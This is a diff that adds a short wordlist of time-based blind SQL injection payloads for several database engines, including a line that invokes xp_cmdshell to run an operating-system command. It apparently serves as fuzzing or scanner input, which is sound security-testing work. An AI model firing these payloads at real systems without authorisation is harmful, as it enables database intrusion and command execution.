@@ -1,0 +1,10 @@
+' AND SLEEP(5)--
+' AND SLEEP(5)#
+'; WAITFOR DELAY '0:0:5'--
+1; SELECT pg_sleep(5)--
+1 AND SLEEP(5)
+' OR SLEEP(5)--
+' AND (SELECT * FROM (SELECT(SLEEP(5)))a)--
+'; EXEC xp_cmdshell('sleep 5')--
+1 OR pg_sleep(5)--
+1 AND 1=1 WAITFOR DELAY '0:0:5'--
